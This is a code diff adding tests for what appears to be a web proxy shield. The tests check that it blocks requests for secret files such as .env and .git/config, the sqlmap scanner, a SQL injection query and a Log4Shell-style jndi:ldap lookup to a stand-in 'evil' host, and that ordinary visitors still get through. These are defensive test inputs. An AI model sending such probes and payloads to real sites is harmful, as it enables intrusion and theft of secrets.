@@ -81,3 +81,29 @@ test("every other state gets its own page", async () => {
   const down = await go("https://boom.safe.gm/");
   assert.equal(down.status, 503); assert.equal(down.headers.get("cache-control"), "no-store");
 });
+
+test("shield blocks attack tools, secret files and injection attempts before the customer's site", async () => {
+  lastUpstream = null;
+  assert.equal((await go("https://prox.safe.gm/.env")).status, 404);
+  assert.equal((await go("https://prox.safe.gm/.git/config")).status, 404);
+  assert.equal((await go("https://prox.safe.gm/%2e%65nv")).status, 404);
+  assert.equal((await go("https://prox.safe.gm/backup.sql.gz")).status, 404);
+  assert.equal((await go("https://prox.safe.gm/", { headers: { "user-agent": "sqlmap/1.7" } })).status, 403);
+  assert.equal((await go("https://prox.safe.gm/item?id=1%20UNION%20SELECT%20password")).status, 403);
+  assert.equal((await go("https://prox.safe.gm/?x=${jndi:ldap://evil}")).status, 403);
+  assert.equal((await go("https://prox.safe.gm/", { method: "PROPFIND" })).status, 405);
+  assert.equal(lastUpstream, null); // none of it reached the customer's site
+  // normal visitors still get through, with their real IP passed on
+  const ok = await go("https://prox.safe.gm/shop?q=bags", { headers: { "user-agent": "Mozilla/5.0", "cf-connecting-ip": "41.223.1.2" } });
+  assert.equal(ok.status, 200);
+  assert.equal(lastUpstream.init.headers.get("x-forwarded-for"), "41.223.1.2");
+  assert.equal(ok.headers.get("x-frame-options"), "SAMEORIGIN");
+  assert.equal(ok.headers.get("server"), null);
+  assert.equal((await go("https://page.safe.gm/wp-content/uploads/cake.jpg")).status, 200); // WordPress paths are fine
+});
+
+test("optional speed limit returns 429 when the binding says so", async () => {
+  const limited = { ...env, RATE_LIMITER: { limit: async () => ({ success: false }) } };
+  const r = await handle(new Request("https://prox.safe.gm/"), limited, { waitUntil() {} }, deps);
+  assert.equal(r.status, 429); assert.equal(r.headers.get("retry-after"), "60");
+});
